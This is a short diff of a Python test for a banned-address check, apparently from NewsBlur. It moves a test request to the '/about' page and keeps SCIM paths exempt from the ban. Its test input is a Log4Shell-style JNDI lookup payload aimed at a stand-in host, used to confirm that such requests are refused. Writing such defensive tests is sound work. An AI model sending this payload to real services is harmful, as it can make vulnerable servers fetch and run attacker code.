@@ -230,9 +230,9 @@ class Test_BannedAddress(TestCase):
     def test_scim_requests_alone_are_left_out_of_the_ban_check(self):
         """SCIM requests (apps/team/scim.py), by their path prefix alone; the same address's other requests are
         checked as before."""
-        self.assertEqual(self._front_page(self.SENDER, q="${jndi:ldap://example.test/a}").status_code, 403)
+        self.assertEqual(self._about_page(self.SENDER, q="${jndi:ldap://example.test/a}").status_code, 403)
 
-        for path in ("/", "/scim/Users", "/scim/v2"):
+        for path in ("/about", "/scim/Users", "/scim/v2"):
             with self.subTest(path=path):
                 refused = self.client.get(
                     path, HTTP_HOST="www.newsblur.com", HTTP_X_FORWARDED_FOR=self.SENDER
